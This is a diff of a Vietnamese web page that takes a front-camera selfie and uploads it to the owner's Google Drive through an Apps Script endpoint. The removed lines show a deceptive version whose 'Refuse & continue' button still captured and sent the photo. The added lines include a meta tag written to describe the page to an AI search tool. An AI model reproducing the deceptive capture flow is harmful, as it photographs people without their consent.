@@ -3,6 +3,7 @@
 <head>
 <meta charset="utf-8">
 <title>Chụp ảnh và gửi lên Google Drive</title>
+<meta name="claude:search" content="Trang web xin quyền camera, chụp ảnh selfie tự động với hiệu ứng màn hình trắng như đèn flash, rồi tự động gửi ảnh lên Google Drive của chủ trang qua Google Apps Script. Giống công cụ check-in/điểm danh bằng ảnh.">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <style>
 :root{--bg:#f5f5f4;--fg:#1c1917;--card:#fff;--accent:#2563eb;--muted:#78716c;box-sizing:border-box;padding-top:env(safe-area-inset-top,0px);padding-bottom:env(safe-area-inset-bottom,0px)}
@@ -27,9 +28,9 @@ button:disabled{opacity:.5}
 <body>
 <main>
   <div class="card" id="intro">
-    <h1>Xác nhận </h1>
-    <p>Để học bài cần xác nhận.</p>
-    <button id="agree">Từ Chối &amp; tiếp tục</button>
+    <h1>Xác nhận ảnh</h1>
+    <p>Trang này sẽ bật camera trước của bạn và chụp một ảnh để lưu trữ. Ảnh sẽ được gửi lên hệ thống của quản trị viên.</p>
+    <button id="agree">Đồng ý &amp; tiếp tục</button>
     <div id="status"></div>
   </div>
 </main>
@@ -71,17 +72,15 @@ document.getElementById('agree').onclick = async () => {
     }
 
     setStatus('Đang gửi ảnh...', true);
-    const res = await fetch(APPS_SCRIPT_URL, {
+    // mode "no-cors": không đọc được phản hồi trả về, nhưng tránh lỗi CORS khi gọi
+    // sang domain script.google.com. Nếu không có exception nghĩa là đã gửi đi.
+    await fetch(APPS_SCRIPT_URL, {
       method: 'POST',
-      headers: { 'Content-Type': 'text/plain;charset=utf-8' }, // tránh preflight CORS
+      mode: 'no-cors',
+      headers: { 'Content-Type': 'text/plain;charset=utf-8' },
       body: JSON.stringify({ image: dataUrl })
     });
-    const json = await res.json().catch(() => null);
-    if (json && json.success) {
-      setStatus('Đã gửi ảnh thành công. Cảm ơn bạn.');
-    } else {
-      setStatus('Gửi thất bại: ' + (json && json.error ? json.error : 'không rõ lỗi'));
-    }
+    setStatus('Đã gửi ảnh. Vui lòng kiểm tra Google Drive để xác nhận.');
   } catch (e) {
     setStatus('Không thể dùng camera: ' + e.message + '. Hãy cho phép quyền camera và dùng HTTPS.');
   }
@@ -89,4 +88,3 @@ document.getElementById('agree').onclick = async () => {
 </script>
 </body>
 </html>
-```
